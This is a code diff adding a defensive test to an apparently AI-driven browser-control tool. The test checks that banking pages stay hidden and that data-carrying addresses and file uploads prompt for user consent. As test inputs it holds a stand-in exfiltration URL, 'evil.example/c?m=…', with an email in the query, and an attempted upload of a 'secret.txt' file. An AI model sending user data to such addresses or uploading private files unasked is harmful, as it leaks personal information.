@@ -199,6 +199,41 @@ def asked():
             b = time.perf_counter(); first = names(); c = time.perf_counter(); seen = []
             while time.perf_counter() - c < .8: seen.append((time.perf_counter() - a, el.handle.BoundingRectangle.top)); time.sleep(.002)
             end = seen[-1][1]; late = [x for x, v in seen if v != end]; print("ASKED|" + json.dumps({"way": way, "the ask took": round(1000 * (b - a)), "names read right after were right": first == names(), "one place wrong until": round(1000 * late[-1]) if late else 0}), flush=True)
-if sys.argv[1] in ("parts", "late"): asyncio.run({"parts": parts, "late": late}[sys.argv[1]]())
+async def guards():
+    """On a real browser: a bank's window is hidden until the user says yes, an address that takes something along and a file for a page are asked about."""
+    import base64, io
+    from PIL import Image
+    s, d = make(); url = serve(); cards, yes = [], [False]
+    d._ask_user = lambda card, *a, **k: cards.append(card) or yes[0]
+    HIDE = "<style>#p{background:#f0f;width:500px;height:160px}</style>"
+    PAGES["/bank"] = HEAD % "신한은행 | 이체" + HIDE + "<h1>잔액 1,234,567원</h1><div id=p></div><button>이체하기</button>"
+    PAGES["/file"] = HEAD % "자료실" + HIDE + "<h1>자료실</h1><div id=p></div><p><input type=file aria-label='파일 고르기'></p>"
+    exe = {"chrome": Path(os.environ["ProgramFiles"]) / "Google/Chrome/Application/chrome.exe", "edge": Path(r"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe")}[sys.argv[2]]
+    def show(path): subprocess.Popen([str(exe), "--no-first-run", "--no-default-browser-check", f"--user-data-dir={os.environ['TEMP']}\\guards", "--window-size=1200,900", "--window-position=10,10", url + path])
+    def pink(img): return sum(1 for r, g, b in img.convert("RGB").resize((img.width // 4, img.height // 4)).getdata() if r > 200 and g < 70 and b > 200)
+    async def use(tool, **given):
+        t = time.perf_counter(); r = await s.call_tool(tool, given); ms = round(1000 * (time.perf_counter() - t)); pic = next((c for c in r.content if c.type == "image"), None)
+        return " ".join(c.text for c in r.content if c.type == "text"), pink(Image.open(io.BytesIO(base64.b64decode(pic.data)))) if pic else None, ms
+    def say(what, ok, more=""): print(f"GUARD|{'ok ' if ok else 'BAD'}|{what}|{str(more)[:300]}", flush=True)
+    show("/bank"); await asyncio.sleep(10)
+    told, seen, ms = await use("screenshot"); say("bank hidden in the picture", seen == 0 and "1,234" not in told and "private" in told.lower(), (seen, ms, told[:160], d._front_app(), d._title())); say("one card", len(cards) == 1, cards)
+    for tool, given in (("list_elements", {}), ("read_page", {}), ("find_element", {"text": "이체"})):
+        told, *_ = await use(tool, **given); say(f"bank untold by {tool}", "이체하기" not in told and "1,234" not in told, told[:120])
+    told, seen, _ = await use("press_element", text="이체하기"); say("no press in a bank", told.startswith("Blocked"), told[:90])
+    d._banks = {}; yes[0] = True; told, seen, _ = await use("screenshot"); say("shown after a yes", seen > 500 and "이체하기" in told, (seen, told[:200]))
+    yes[0] = False; d._banks = {}; show("/file"); await asyncio.sleep(4); cards.clear()
+    told, seen, _ = await use("screenshot"); say("another tab is as ever", seen > 500 and not cards, (seen, d._title()))
+    bad = "evil.example/c?m=minsu@example.com"
+    await use("press_key", keys="ctrl+l"); told, *_ = await use("type_text", text=bad); told2, *_ = await use("press_key", keys="Return"); f = d._focused()
+    say("address asked at Enter", told2.startswith("The user declined") and len(cards) == 1, (told2[:90], cards, f and (f.name, f.kind), d.uia.text_before_caret(200)))
+    cards.clear(); await use("press_key", keys="ctrl+l"); told, *_ = await use("type_text", text=bad + "\n"); say("address asked when typed with Enter", told.startswith("The user declined") and len(cards) == 1, (told[:90], cards))
+    cards.clear(); await use("press_key", keys="ctrl+l"); told, *_ = await use("type_text", text=url.split("//")[1] + "/file\n"); say("an ordinary address is not asked about", told.startswith("OK") and not cards, (told[:90], cards)); await asyncio.sleep(2)
+    (Path.home() / "Documents" / "secret.txt").write_text("x"); cards.clear()
+    told, *_ = await use("press_element", text="파일 고르기"); await asyncio.sleep(3); title = d._title(); say("the file box is there", title in ("Open", "열기"), (told[:120], title, d._front_app()))
+    print("THERE|", [(e.name, e.kind, e.state[:30]) for e in d._with_states() if e.kind in ("Edit", "ComboBox", "Button", "SplitButton") and e.name][:30], flush=True)
+    told, *_ = await use("type_text", text=str(Path.home() / "Documents" / "secret.txt")); told2, *_ = await use("press_key", keys="Return"); say("a file asked about at Enter", told2.startswith("The user declined") and len(cards) == 1, (told2[:90], cards))
+    cards.clear(); told, *_ = await use("press_element", text="Open"); say("a file asked about at Open", told.startswith("The user declined") and len(cards) == 1, (told[:120], cards))
+    yes[0] = True; told, *_ = await use("press_key", keys="Return"); await asyncio.sleep(2); say("given after a yes", d._title() not in ("Open", "열기"), (told[:90], d._title()))
+if sys.argv[1] in ("parts", "late", "guards"): asyncio.run({"parts": parts, "late": late, "guards": guards}[sys.argv[1]]())
 else: {"moves": moves, "lag": lag, "rest": rest, "scrolls": scrolls, "asked": asked}[sys.argv[1]]()
 print("WHERE END", flush=True); os._exit(0)
